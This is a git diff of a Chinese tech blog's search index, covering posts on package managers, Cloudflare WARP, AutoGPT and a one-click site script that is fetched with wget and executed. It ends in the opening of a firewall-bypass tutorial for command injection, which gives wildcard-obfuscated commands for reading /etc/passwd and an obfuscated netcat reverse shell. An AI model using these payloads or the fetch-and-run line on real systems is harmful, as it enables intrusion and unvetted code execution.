@@ -61,6 +61,112 @@
       </tags>
   </entry>
   <entry>
+    <title>node-npm,yarn和pnpm区别</title>
+    <url>/2023/08/13/node-npm-yarn%E5%92%8Cpnpm%E5%8C%BA%E5%88%AB/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>简单总结下npm,yarn和pnpm三种包管理器的区别</p>
+<span id="more"></span>
+
+<h2 id="一-npm"><a href="#一-npm" class="headerlink" title="一 npm"></a>一 npm</h2><h4 id="1-简述"><a href="#1-简述" class="headerlink" title="1 简述"></a>1 简述</h4><p>npm 是 Node Package Manager 的缩写，是一个 NodeJS 包管理和分发工具，我们可以使用它发布、安装和卸载 NodeJS 包。npm 是 JavaScript 运行时环境 Node.js 的默认包管理器。</p>
+<h4 id="2-官网"><a href="#2-官网" class="headerlink" title="2 官网"></a>2 官网</h4><p><a href="https://www.npmjs.com/">https://www.npmjs.com/</a></p>
+<h4 id="3-说明"><a href="#3-说明" class="headerlink" title="3 说明"></a>3 说明</h4><p><strong>npm2</strong>存在很严重的依赖嵌套关系</p>
+<pre><code>node_modules
+- package-A
+-- node_modules
+--- package-B
+----- node_modules
+------ package-C
+-------- some-really-really-really-long-file-name-in-package-c.js
+</code></pre>
+<p><strong>npm3</strong>扁平依赖</p>
+<pre><code>node_modules
+- package-A
+-- node_modules
+--- package-B
+----- node_modules
+------ package-C
+-------- some-really-really-really-long-file-name-in-package-c.js
+</code></pre>
+<p><code>npm</code>必须首先遍历所有的项目依赖关系，然后再决定如何生成扁平的<code>node_modules</code>目录结构。npm必须为所有使用到的模块构建一个完整的依赖关系树，这是一个耗时的操作,是<a href="https://link.juejin.cn/?target=https://github.com/npm/npm/issues/8826">npm安装速度慢的一个很重要的原因</a>。本地缓存的内容可以通过<code>npm cache ls</code>命令进行查看。本地缓存的设计有助于减少安装时间。</p>
+<h2 id="二-yarn"><a href="#二-yarn" class="headerlink" title="二 yarn"></a>二 yarn</h2><h4 id="1-简述-1"><a href="#1-简述-1" class="headerlink" title="1 简述"></a>1 简述</h4><p>yarn 是 facebook 等公司在 npm v3 时推出的一个新的开源的 Node Package Manager，它的出现是为了弥补 npm 当时安装速度慢、依赖包版本不一致等问题。</p>
+<h4 id="2-官网-1"><a href="#2-官网-1" class="headerlink" title="2 官网"></a>2 官网</h4><p><a href="https://yarnpkg.com/">https://yarnpkg.com/</a></p>
+<h4 id="3-说明-1"><a href="#3-说明-1" class="headerlink" title="3 说明"></a>3 说明</h4><p>它的出现是为了弥补 npm 当时安装速度慢、依赖包版本不一致等问题。每个yarn安装都会生成一个类似于<code>npm-shrinkwrap.json</code>的<code>yarn.lock</code>文件，而且它是默认创建的。除了常规信息之外，<code>yarn.lock</code>文件还包含要安装的内容的校验和，以确保使用的库的版本相同。<code>yarn</code>无需互联网连接就能安装本地缓存的依赖项，它提供了离线模式。</p>
+<p>yarn 有以下优点：</p>
+<ol>
+<li><p>安装速度快</p>
+<ul>
+<li>并行安装：npm 是按照队列依次安装每个 package，当前一个 package 安装完成之后，才能继续后面的安装。而 Yarn 是同步执行所有任务。</li>
+<li>缓存：如果一个 package 之前已经安装过，yarn 会直接从缓存中获取，而不是重新下载。</li>
+</ul>
+</li>
+<li><p>版本统一</p>
+<p>yarn 创新性的新增了 yarn.lock 文件，它是 yarn 在安装依赖包时，自动生成的一个文件，作用是记录 yarn 安装的每个 package 的版本，保证之后 install 时的版本一致。不过随着后来 npm 也新增了作用相同的 package-lock.json，这个优势已经不太明显。</p>
+</li>
+</ol>
+<h2 id="三-pnpm"><a href="#三-pnpm" class="headerlink" title="三 pnpm"></a>三 pnpm</h2><h4 id="1-简述-2"><a href="#1-简述-2" class="headerlink" title="1 简述"></a>1 简述</h4><p>2017 年 pnpm 推出。全称 Performance NPM，即高性能的 npm。</p>
+<h4 id="2-官网-2"><a href="#2-官网-2" class="headerlink" title="2 官网"></a>2 官网</h4><p><a href="https://pnpm.io/">https://pnpm.io/</a></p>
+<h4 id="3-说明-2"><a href="#3-说明-2" class="headerlink" title="3 说明"></a>3 说明</h4><p>pnpm采用了一种巧妙的方法，利用硬链接和符号链接来避免复制所有本地缓存源文件,同一个包 pnpm 只会安装一次，磁盘中只有一个地方写入，后面再次使用都会直接使 hardlink。即使一个包的不同版本，pnpm 也会极大程度地复用之前版本的代码。举个例子，比如 lodash 有 100 个文件，更新版本之后多了一个文件，那么磁盘当中并不会重新写入 101 个文件，而是保留原来的 100 个文件的 hardlink，仅仅写入那一个新增的文件。</p>
+<h2 id="四-命令对比"><a href="#四-命令对比" class="headerlink" title="四 命令对比"></a>四 命令对比</h2><h3 id="npm-yarn-和-pnpm-之间命令的区别"><a href="#npm-yarn-和-pnpm-之间命令的区别" class="headerlink" title="npm yarn 和 pnpm 之间命令的区别"></a>npm yarn 和 pnpm 之间命令的区别</h3><table>
+<thead>
+<tr>
+<th>-</th>
+<th>npm</th>
+<th>yarn</th>
+<th>pnpm</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Install all</td>
+<td>npm install</td>
+<td>yarn</td>
+<td>pnpm install</td>
+</tr>
+<tr>
+<td>Install</td>
+<td>npm install [package]</td>
+<td>yarn add [package]</td>
+<td>pnpm add [package]</td>
+</tr>
+<tr>
+<td></td>
+<td>npm install [package] -D</td>
+<td>yarn add [package] -D</td>
+<td>pnpm add -D [package]</td>
+</tr>
+<tr>
+<td></td>
+<td>npm install [package] -g</td>
+<td>yarn global add [package]</td>
+<td>pnpm add -g [package]</td>
+</tr>
+<tr>
+<td>Uninstall</td>
+<td>npm uninstall [package]</td>
+<td>yarn remove [package]</td>
+<td>pnpm remove [package]</td>
+</tr>
+<tr>
+<td>Update</td>
+<td>npm update [package]</td>
+<td>yarn upgrade [package]</td>
+<td>pnpm update [package]</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>参考文档</p>
+<p><a href="http://events.jianshu.io/p/e02ffa9effe6">npm、 yarn 和 pnpm 的区别 - 简书 (jianshu.io)</a></p>
+<p><a href="https://juejin.cn/post/6844903616109641736">一文看懂npm、yarn、pnpm之间的区别 - 掘金 (juejin.cn)</a></p>
+</blockquote>
+]]></content>
+      <categories>
+        <category>Web</category>
+      </categories>
+      <tags>
+        <tag>npm</tag>
+        <tag>yarn</tag>
+        <tag>pnpm</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>OWASP TOP 10漏洞介绍</title>
     <url>/2023/07/21/OWASP-TOP-10%E6%BC%8F%E6%B4%9E%E4%BB%8B%E7%BB%8D/</url>
     <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>OWASP项目最具权威的就是其“十大安全漏洞列表”,这个列表总结了Web应用程序最可能、最常见、最危险的十大漏洞</p>
@@ -280,168 +386,6 @@
       </tags>
   </entry>
   <entry>
-    <title>node-npm,yarn和pnpm区别</title>
-    <url>/2023/08/13/node-npm-yarn%E5%92%8Cpnpm%E5%8C%BA%E5%88%AB/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>简单总结下npm,yarn和pnpm三种包管理器的区别</p>
-<span id="more"></span>
-
-<h2 id="一-npm"><a href="#一-npm" class="headerlink" title="一 npm"></a>一 npm</h2><h4 id="1-简述"><a href="#1-简述" class="headerlink" title="1 简述"></a>1 简述</h4><p>npm 是 Node Package Manager 的缩写，是一个 NodeJS 包管理和分发工具，我们可以使用它发布、安装和卸载 NodeJS 包。npm 是 JavaScript 运行时环境 Node.js 的默认包管理器。</p>
-<h4 id="2-官网"><a href="#2-官网" class="headerlink" title="2 官网"></a>2 官网</h4><p><a href="https://www.npmjs.com/">https://www.npmjs.com/</a></p>
-<h4 id="3-说明"><a href="#3-说明" class="headerlink" title="3 说明"></a>3 说明</h4><p><strong>npm2</strong>存在很严重的依赖嵌套关系</p>
-<pre><code>node_modules
-- package-A
--- node_modules
---- package-B
------ node_modules
------- package-C
--------- some-really-really-really-long-file-name-in-package-c.js
-</code></pre>
-<p><strong>npm3</strong>扁平依赖</p>
-<pre><code>node_modules
-- package-A
--- node_modules
---- package-B
------ node_modules
------- package-C
--------- some-really-really-really-long-file-name-in-package-c.js
-</code></pre>
-<p><code>npm</code>必须首先遍历所有的项目依赖关系，然后再决定如何生成扁平的<code>node_modules</code>目录结构。npm必须为所有使用到的模块构建一个完整的依赖关系树，这是一个耗时的操作,是<a href="https://link.juejin.cn/?target=https://github.com/npm/npm/issues/8826">npm安装速度慢的一个很重要的原因</a>。本地缓存的内容可以通过<code>npm cache ls</code>命令进行查看。本地缓存的设计有助于减少安装时间。</p>
-<h2 id="二-yarn"><a href="#二-yarn" class="headerlink" title="二 yarn"></a>二 yarn</h2><h4 id="1-简述-1"><a href="#1-简述-1" class="headerlink" title="1 简述"></a>1 简述</h4><p>yarn 是 facebook 等公司在 npm v3 时推出的一个新的开源的 Node Package Manager，它的出现是为了弥补 npm 当时安装速度慢、依赖包版本不一致等问题。</p>
-<h4 id="2-官网-1"><a href="#2-官网-1" class="headerlink" title="2 官网"></a>2 官网</h4><p><a href="https://yarnpkg.com/">https://yarnpkg.com/</a></p>
-<h4 id="3-说明-1"><a href="#3-说明-1" class="headerlink" title="3 说明"></a>3 说明</h4><p>它的出现是为了弥补 npm 当时安装速度慢、依赖包版本不一致等问题。每个yarn安装都会生成一个类似于<code>npm-shrinkwrap.json</code>的<code>yarn.lock</code>文件，而且它是默认创建的。除了常规信息之外，<code>yarn.lock</code>文件还包含要安装的内容的校验和，以确保使用的库的版本相同。<code>yarn</code>无需互联网连接就能安装本地缓存的依赖项，它提供了离线模式。</p>
-<p>yarn 有以下优点：</p>
-<ol>
-<li><p>安装速度快</p>
-<ul>
-<li>并行安装：npm 是按照队列依次安装每个 package，当前一个 package 安装完成之后，才能继续后面的安装。而 Yarn 是同步执行所有任务。</li>
-<li>缓存：如果一个 package 之前已经安装过，yarn 会直接从缓存中获取，而不是重新下载。</li>
-</ul>
-</li>
-<li><p>版本统一</p>
-<p>yarn 创新性的新增了 yarn.lock 文件，它是 yarn 在安装依赖包时，自动生成的一个文件，作用是记录 yarn 安装的每个 package 的版本，保证之后 install 时的版本一致。不过随着后来 npm 也新增了作用相同的 package-lock.json，这个优势已经不太明显。</p>
-</li>
-</ol>
-<h2 id="三-pnpm"><a href="#三-pnpm" class="headerlink" title="三 pnpm"></a>三 pnpm</h2><h4 id="1-简述-2"><a href="#1-简述-2" class="headerlink" title="1 简述"></a>1 简述</h4><p>2017 年 pnpm 推出。全称 Performance NPM，即高性能的 npm。</p>
-<h4 id="2-官网-2"><a href="#2-官网-2" class="headerlink" title="2 官网"></a>2 官网</h4><p><a href="https://pnpm.io/">https://pnpm.io/</a></p>
-<h4 id="3-说明-2"><a href="#3-说明-2" class="headerlink" title="3 说明"></a>3 说明</h4><p>pnpm采用了一种巧妙的方法，利用硬链接和符号链接来避免复制所有本地缓存源文件,同一个包 pnpm 只会安装一次，磁盘中只有一个地方写入，后面再次使用都会直接使 hardlink。即使一个包的不同版本，pnpm 也会极大程度地复用之前版本的代码。举个例子，比如 lodash 有 100 个文件，更新版本之后多了一个文件，那么磁盘当中并不会重新写入 101 个文件，而是保留原来的 100 个文件的 hardlink，仅仅写入那一个新增的文件。</p>
-<h2 id="四-命令对比"><a href="#四-命令对比" class="headerlink" title="四 命令对比"></a>四 命令对比</h2><h3 id="npm-yarn-和-pnpm-之间命令的区别"><a href="#npm-yarn-和-pnpm-之间命令的区别" class="headerlink" title="npm yarn 和 pnpm 之间命令的区别"></a>npm yarn 和 pnpm 之间命令的区别</h3><table>
-<thead>
-<tr>
-<th>-</th>
-<th>npm</th>
-<th>yarn</th>
-<th>pnpm</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>Install all</td>
-<td>npm install</td>
-<td>yarn</td>
-<td>pnpm install</td>
-</tr>
-<tr>
-<td>Install</td>
-<td>npm install [package]</td>
-<td>yarn add [package]</td>
-<td>pnpm add [package]</td>
-</tr>
-<tr>
-<td></td>
-<td>npm install [package] -D</td>
-<td>yarn add [package] -D</td>
-<td>pnpm add -D [package]</td>
-</tr>
-<tr>
-<td></td>
-<td>npm install [package] -g</td>
-<td>yarn global add [package]</td>
-<td>pnpm add -g [package]</td>
-</tr>
-<tr>
-<td>Uninstall</td>
-<td>npm uninstall [package]</td>
-<td>yarn remove [package]</td>
-<td>pnpm remove [package]</td>
-</tr>
-<tr>
-<td>Update</td>
-<td>npm update [package]</td>
-<td>yarn upgrade [package]</td>
-<td>pnpm update [package]</td>
-</tr>
-</tbody></table>
-<blockquote>
-<p>参考文档</p>
-<p><a href="http://events.jianshu.io/p/e02ffa9effe6">npm、 yarn 和 pnpm 的区别 - 简书 (jianshu.io)</a></p>
-<p><a href="https://juejin.cn/post/6844903616109641736">一文看懂npm、yarn、pnpm之间的区别 - 掘金 (juejin.cn)</a></p>
-</blockquote>
-]]></content>
-      <categories>
-        <category>Web</category>
-      </categories>
-      <tags>
-        <tag>npm</tag>
-        <tag>yarn</tag>
-        <tag>pnpm</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>一键脚本建站</title>
-    <url>/2023/08/13/%E4%B8%80%E9%94%AE%E8%84%9A%E6%9C%AC%E5%BB%BA%E7%AB%99/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>一键脚本上线！内置LDNMP建站脚本！</p>
-<span id="more"></span>
-
-<p>安装下载工具</p>
-<p>如果没有安装，则可以使用<code>yum</code>命令进行安装，命令格式如下：</p>
-<pre><code class="text">yum -y install wget
-</code></pre>
-<p>这里的参数<code>-y</code>表对对于安装软件包之前的任何提示进行确认，相当于如果询问你“是否****[y&#x2F;n]”，你默认选择<code>y</code>。</p>
-<p>如果您使用的是其他的发行版例如<a href="https://link.zhihu.com/?target=https://linux265.com/distro/45.html">Ubuntu</a>，<a href="https://link.zhihu.com/?target=https://linux265.com/distro/10.html">Debian</a>，一般系统默认安装有wget命令，如果没有安装可以通过以下命令安装。</p>
-<pre><code class="text">sudo apt install wget
-</code></pre>
-<p><strong>一键脚本</strong></p>
-<pre><code>wget https://blog.alone-hk.cn//Download/kejilion.sh &amp;&amp; chmod +x kejilion.sh &amp;&amp; ./kejilion.sh
-</code></pre>
-<p>若以上地址你无法使用请尝试</p>
-<pre><code>wget https://blog.alone-hk.cn//Download/kejilion.sh &amp;&amp; chmod +x kejilion.sh &amp;&amp; ./kejilion.sh
-</code></pre>
-<p>脚本展示图</p>
-<p><a href="https://s1.ax1x.com/2023/08/13/pPufa9K.png"><img src="https://s1.ax1x.com/2023/08/13/pPufa9K.png" alt="img"></a></p>
-<p>目前只支持Ubuntu和Debian系统，暂不支持其它系统！</p>
-<p>此脚本目前比较基础，会不断进化，整合大家常用的脚本。方便使用。</p>
-<p>LDNMP属于原创内容，建站更方便。</p>
-]]></content>
-      <categories>
-        <category>Web</category>
-      </categories>
-      <tags>
-        <tag>建站</tag>
-        <tag>warp</tag>
-        <tag>Docker</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>什么是全自动 AI？AutoGPT 安装部署使用教程</title>
-    <url>/2023/07/21/%E4%BB%80%E4%B9%88%E6%98%AF%E5%85%A8%E8%87%AA%E5%8A%A8-AI%EF%BC%9F/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>AutoGPT 安装部署使用教程</p>
-<span id="more"></span>
-
-<p>视频教程:</p>
-<p>AgentGPT: <a href="https://agentgpt.reworkd.ai/">https://agentgpt.reworkd.ai/</a></p>
-<p>AutoGPT 安装指令: <a href="https://github.com/Significant-Gravitas/Auto-GPT">https://github.com/Significant-Gravitas/Auto-GPT</a></p>
-<p>OpenAI API Key: <a href="https://platform.openai.com/account/api-keys">https://platform.openai.com/account/api-keys</a></p>
-<p>Pinecone API Key: <a href="https://app.pinecone.io/organizations">https://app.pinecone.io/organizations</a></p>
-]]></content>
-      <categories>
-        <category>实用分享</category>
-      </categories>
-      <tags>
-        <tag>ai</tag>
-        <tag>AutoGPT</tag>
-        <tag>人工智能</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>人工智能AI大战：BARD、ChatGPT、Bing和文心一言谁更具有优势？</title>
     <url>/2023/07/21/%E4%BA%BA%E5%B7%A5%E6%99%BA%E8%83%BDAI%E5%A4%A7%E6%88%98/</url>
     <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>不管是bard还是百度的AI现在都得等待候补，也就是排队，所以目前只能无限期等待下去，但是第一批用户已经在查通过平台上遨游了好几个月了.</p>
@@ -505,6 +449,41 @@
       </tags>
   </entry>
   <entry>
+    <title>一键脚本建站</title>
+    <url>/2023/08/13/%E4%B8%80%E9%94%AE%E8%84%9A%E6%9C%AC%E5%BB%BA%E7%AB%99/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>一键脚本上线！内置LDNMP建站脚本！</p>
+<span id="more"></span>
+
+<p>安装下载工具</p>
+<p>如果没有安装，则可以使用<code>yum</code>命令进行安装，命令格式如下：</p>
+<pre><code class="text">yum -y install wget
+</code></pre>
+<p>这里的参数<code>-y</code>表对对于安装软件包之前的任何提示进行确认，相当于如果询问你“是否****[y&#x2F;n]”，你默认选择<code>y</code>。</p>
+<p>如果您使用的是其他的发行版例如<a href="https://link.zhihu.com/?target=https://linux265.com/distro/45.html">Ubuntu</a>，<a href="https://link.zhihu.com/?target=https://linux265.com/distro/10.html">Debian</a>，一般系统默认安装有wget命令，如果没有安装可以通过以下命令安装。</p>
+<pre><code class="text">sudo apt install wget
+</code></pre>
+<p><strong>一键脚本</strong></p>
+<pre><code>wget https://blog.alone-hk.cn//Download/kejilion.sh &amp;&amp; chmod +x kejilion.sh &amp;&amp; ./kejilion.sh
+</code></pre>
+<p>若以上地址你无法使用请尝试</p>
+<pre><code>wget https://blog.alone-hk.cn//Download/kejilion.sh &amp;&amp; chmod +x kejilion.sh &amp;&amp; ./kejilion.sh
+</code></pre>
+<p>脚本展示图</p>
+<p><a href="https://s1.ax1x.com/2023/08/13/pPufa9K.png"><img src="https://s1.ax1x.com/2023/08/13/pPufa9K.png" alt="img"></a></p>
+<p>目前只支持Ubuntu和Debian系统，暂不支持其它系统！</p>
+<p>此脚本目前比较基础，会不断进化，整合大家常用的脚本。方便使用。</p>
+<p>LDNMP属于原创内容，建站更方便。</p>
+]]></content>
+      <categories>
+        <category>Web</category>
+      </categories>
+      <tags>
+        <tag>建站</tag>
+        <tag>warp</tag>
+        <tag>Docker</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>一试报名记 ·业余无线电</title>
     <url>/2025/07/09/%E4%B8%80%E8%AF%95%E6%8A%A5%E5%90%8D%E8%AE%B0%20%C2%B7%E4%B8%9A%E4%BD%99%E6%97%A0%E7%BA%BF%E7%94%B5/</url>
     <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>我是科技玩家，2024年11月在B站看到无线电视频后，开始了解并下载了智谱。<br> 2025年6月成功报名并通过省内操作证考试，考试当天遇雨幸得友人相助，最终满分通过。<br> 随后设台，取得呼号 <strong>BH3RYU</strong>，正式成为业余无线电爱好者。<br> 期待在电波世界结识更多朋友！</p>
@@ -520,6 +499,66 @@
 <p>六月十八日，操作证号下，欣然设台，旋即准备申请。二十日提交相关材料，二十三日核证既成，余遂得呼号 BH3RYU，志气高扬，如愿以偿。自此，身入无线之门，志在连通四海，追风逐电，发声于空中万里之外。</p>
 <p>新人报道，愿与众台共学共进，敬祈多多指教，无吝赐教是幸！</p>
 ]]></content>
+  </entry>
+  <entry>
+    <title>使用cloudflarre warp保护你的ip</title>
+    <url>/2023/08/09/%E4%BD%BF%E7%94%A8cloudflarre-warp%E4%BF%9D%E6%8A%A4%E4%BD%A0%E7%9A%84ip/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>cloudfare出品的WARP，它支持多种平台，windows 、Linux、MacOS 和安卓</p>
+<span id="more"></span>
+
+<p>最近比较火的一个魔法，那就是由cloudfare出品的WARP，它支持多种平台，windows 、Linux、MacOS 和安卓，苹果端都可以轻松使用。不仅如此，只要我们注册一个团队账户，还可以无限流量使用，而且速度丝毫不差，比起很多免费的魔法来说，真的是非常的流畅，在YouTube上看4k视频也是轻轻松松。</p>
+<p>相信不少小伙伴已经体验过了，但是还有一部分小伙伴非常疑惑，为什么自己安装测试之后，发现和博主说的相差很大，不仅网速非常卡，而且有一部分甚至无法连接，一直卡在链接界面。那是因为啊，通过这个WARP客户端自动分配的对端IP地址，仅仅是根据你所在地的位置，分配一个就近的ip ，而不是分配一个网速最快的，延迟最小的IP地址。也就是说，有一部分同学需要通过优选IP，才能实现更低延迟，更快的速度！<br>那么我们现在就来讲一下，如何通过优选IP来让WARP实现真正的高速低延迟的访问，解决大家无法连接，或者连接上也非常卡的问题。</p>
+<p>为了照顾很多新手同学，我就从注册和下载客户端开始讲起，已经知道如何操作使用的同学，可以直接跳到视频后半部分，观看如何进行IP优选。</p>
+<h2 id="正式开始"><a href="#正式开始" class="headerlink" title="正式开始"></a>正式开始</h2><p>1、访问网址：<a href="https://1.1.1.1/">https://1.1.1.1/</a> 这个网址打不开的同学，<strong>直接从第4步开始操作。</strong> <em><strong><del>那就没办法了吗？</del> 可使用博主提前下载好的安装包</strong></em>  <a href="https://drive.alone-hk.cn/zyxz/10.%E5%B0%8F%E5%B7%A5%E5%85%B7/warp/">点我下载</a>  <strong>若打开提示NOxxx在浏览器地址栏刷新一下就好</strong></p>
+<p>若下载太慢请使用 <a href="https://www.bilibili.com/video/BV11W4y1g7QV/?share_source=copy_web&vd_source=3f75256c56cdcaf5410b3d911906f5bb"><strong>IDM</strong></a>  下载</p>
+<p>2、根据自己的情况，下载对应的客户端，这里需要注意的是，使用iPhone的同学，请用<strong>美区Apple ID</strong>进行下载。</p>
+<p>3、我这里下载windows客户端，下载完成后，点击安装。</p>
+<p><a href="https://imgse.com/i/pPezR2j"><img src="https://s1.ax1x.com/2023/08/10/pPezR2j.png" alt="pPezR2j.png"></a></p>
+<p>4、打开cloudflare官方网站：<a href="https://www.cloudflare.com/zh-cn/">https://www.cloudflare.com/zh-cn/</a> 并进行注册</p>
+<p><a href="https://imgse.com/i/pPez2GQ"><img src="https://s1.ax1x.com/2023/08/10/pPez2GQ.png" alt="pPez2GQ.png"></a></p>
+<p>5、来到左侧列表里的Zero Trust<br>，根据提示一步步注册账号，选择0元的！到结账那一步，直接关闭网页，就等于跳过绑定支付方式。</p>
+<p><a href="https://imgse.com/i/pPezgPg"><img src="https://s1.ax1x.com/2023/08/10/pPezgPg.png" alt="pPezgPg.png"></a></p>
+<p>6、再次回到cloudflare官方网站，点击左侧列表的Zero Trust之后，点击左侧列表my team 第一个，添加邮箱后缀，<strong>如果是谷歌邮箱，那么后缀就是@gmail，如果是qq邮箱，那后缀就是@qq.com</strong></p>
+<p><a href="https://imgse.com/i/pPezWxs"><img src="https://s1.ax1x.com/2023/08/10/pPezWxs.png" alt="pPezWxs.png"></a></p>
+<p>7、添加完成后，也可以直接在此处下载客户端。回到WARP，点击偏好设置，找到账号，登录刚刚申请好的Zero Trust账户即可！</p>
+<p><a href="https://imgse.com/i/pPez4rq"><img src="https://s1.ax1x.com/2023/08/10/pPez4rq.png" alt="pPez4rq.png"></a></p>
+<p><a href="https://imgse.com/i/pPezbiF"><img src="https://s1.ax1x.com/2023/08/10/pPezbiF.png" alt="pPezbiF.png"></a></p>
+<p>6、另一种无限流量获取方式：TG搜索机器人@generatewarpplusbot进行流量添加，需要加入2个群组，回答一个数学题，回答完成后，会送一个密钥，密钥复制，来到WARP客户端，点击偏好设置，点击更改密钥，粘贴刚刚获取的密钥。</p>
+<p><a href="https://imgse.com/i/pPezhMn"><img src="https://s1.ax1x.com/2023/08/10/pPezhMn.png" alt="pPezhMn.png"></a></p>
+<p><a href="https://imgse.com/i/pPezTaT"><img src="https://s1.ax1x.com/2023/08/10/pPezTaT.png" alt="pPezTaT.png"></a></p>
+<p>若无法使用的话这里博主会在公众号不定期更新密钥 <a href="https://mp.weixin.qq.com/mp/profile_ext?action=home&__biz=MzkzNzUyMjQ3Ng==&scene=124#wechat_redirect">点我回复关键字 “warp key”获取</a></p>
+<p>7、想要优选IP的同学，下载这个优选IP程序：<a href="https://short.alone-hk.cn/9qK6B">点击下载</a></p>
+<p><a href="https://imgse.com/i/pPez5q0"><img src="https://s1.ax1x.com/2023/08/10/pPez5q0.png" alt="pPez5q0.png"></a></p>
+<p>8、使用优选IP软件进行优选，2种方式，首先关闭WARP的连接。点击自动方式，自动的如果出错，就换手动的。手动方式1，打开操作。完成后打开根目录的输出文件，选择第一个延迟较低的ip地址和端口。再次打开手动方式2，右键粘贴刚刚的ip地址和端口。回车确认。WARP会自动连接。这就等于优选成功了！</p>
+<p><a href="https://imgse.com/i/pPez7IU"><img src="https://s1.ax1x.com/2023/08/10/pPez7IU.png" alt="pPez7IU.png"></a></p>
+]]></content>
+      <categories>
+        <category>安全</category>
+      </categories>
+      <tags>
+        <tag>cloudflare</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>什么是全自动 AI？AutoGPT 安装部署使用教程</title>
+    <url>/2023/07/21/%E4%BB%80%E4%B9%88%E6%98%AF%E5%85%A8%E8%87%AA%E5%8A%A8-AI%EF%BC%9F/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>AutoGPT 安装部署使用教程</p>
+<span id="more"></span>
+
+<p>视频教程:</p>
+<p>AgentGPT: <a href="https://agentgpt.reworkd.ai/">https://agentgpt.reworkd.ai/</a></p>
+<p>AutoGPT 安装指令: <a href="https://github.com/Significant-Gravitas/Auto-GPT">https://github.com/Significant-Gravitas/Auto-GPT</a></p>
+<p>OpenAI API Key: <a href="https://platform.openai.com/account/api-keys">https://platform.openai.com/account/api-keys</a></p>
+<p>Pinecone API Key: <a href="https://app.pinecone.io/organizations">https://app.pinecone.io/organizations</a></p>
+]]></content>
+      <categories>
+        <category>实用分享</category>
+      </categories>
+      <tags>
+        <tag>ai</tag>
+        <tag>AutoGPT</tag>
+        <tag>人工智能</tag>
+      </tags>
   </entry>
   <entry>
     <title>各网络端口介绍</title>
@@ -1282,6 +1321,119 @@
       </tags>
   </entry>
   <entry>
+    <title>命令注入之Web应用防火墙绕过技巧</title>
+    <url>/2023/07/22/%E5%91%BD%E4%BB%A4%E6%B3%A8%E5%85%A5%E4%B9%8BWeb%E5%BA%94%E7%94%A8%E9%98%B2%E7%81%AB%E5%A2%99%E7%BB%95%E8%BF%87%E6%8A%80%E5%B7%A7/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>使用通配符绕过防火墙规则 例如使用 &#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 来代替 cat &#x2F;etc&#x2F;passwd &#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 其实匹配到的是 &#x2F;bash&#x2F;cat &#x2F;etc&#x2F;passwd</p>
+<span id="more"></span>
+
+<p>使用通配符绕过防火墙规则</p>
+<p>例如使用 &#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 来代替 cat &#x2F;etc&#x2F;passwd</p>
+<p>&#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 其实匹配到的是 &#x2F;bash&#x2F;cat &#x2F;etc&#x2F;passwd</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-22.png" alt="图片"></p>
+<p>有时候我们想用netcat在目标机器上反弹一个端口，那么可以如下操作：</p>
+<p>&#x2F;???&#x2F;n? -e &#x2F;???&#x2F;b??h 127.0.0.1 6666</p>
+<p># &#x2F;bin&#x2F;nc -e &#x2F;bin&#x2F;bash 127.0.0.1 6666</p>
+<p># -e 后面跟上你要执行的程序，在连接成功后会自动运行该程序</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-23.png" alt="图片"></p>
+<p>当然，你还可以使用*星号、[0-9]字符集等匹配符来获取相关信息，有关标准通配符的更多信息可以在终端中键入 命令 man 7 glob，按照手册进行学习。</p>
+<p>使用字符串拼接绕过防火墙规则</p>
+<p>连接字符串的操作符主要有以下几种</p>
+<p>在python、Java中使用 + 号；在PHP、perl中使用 . 号；在lua语言中则使用 .. 符号来连接字符串。而这些编程语言中的一些字符串连接符，有时候在bash中也可以达到字符连接的效果，这就导致我们可以绕过一些Web应用防火墙规则(例如基于关键词匹配的防火墙规则)。</p>
+<p>root@kali:~# echo Mochazz</p>
